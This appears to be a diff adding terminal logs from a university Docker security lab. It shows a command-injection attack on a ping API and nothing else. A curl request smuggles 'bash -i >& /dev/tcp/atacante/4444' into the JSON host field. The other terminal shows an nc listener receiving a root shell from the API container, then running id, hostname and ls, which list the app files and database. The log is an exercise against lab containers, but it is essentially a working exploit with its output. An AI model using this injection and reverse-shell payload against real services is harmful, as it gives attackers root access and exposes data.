@@ -1,0 +1,32 @@
+Terminal B
+root@86aa17356486:/# curl -s http://nginx/ping -H "Content-Type: application/json" -d "{\"host\":\"127.0.0.1; bash -c 'bash -i >& /dev/tcp/atacante/4444 0>&1'\"}"
+<html>
+<head><title>504 Gateway Time-out</title></head>
+<body>
+<center><h1>504 Gateway Time-out</h1></center>
+<hr><center>nginx/1.30.8</center>
+</body>
+</html>
+root@86aa17356486:/# 
+
+Terminal A
+PS C:\Users\santi\OneDrive\Documentos\Universidad\SecurityPy> docker exec -it lab-atacante bash
+root@86aa17356486:/# nc -lvp 4444
+listening on [any] 4444 ...
+connect to [172.18.0.4] from lab-api.securitypy_redlab [172.18.0.2] 35634
+bash: cannot set terminal process group (1): Inappropriate ioctl for device
+bash: no job control in this shell
+root@084112fd3eef:/app# id
+hostname
+ls -la
+cat lab.dbid
+uid=0(root) gid=0(root) groups=0(root)
+root@084112fd3eef:/app# hostname
+084112fd3eef
+root@084112fd3eef:/app# ls -la
+total 20
+drwxr-xr-x 1 root root 4096 Dec  6 01:14 .
+drwxr-xr-x 1 root root 4096 Dec  6 01:14 ..
+-rwxr-xr-x 1 root root 2853 Dec  6 01:10 app.py
+-rw-r--r-- 1 root root 8192 Dec  6 01:14 lab.db
+root@084112fd3eef:/app#
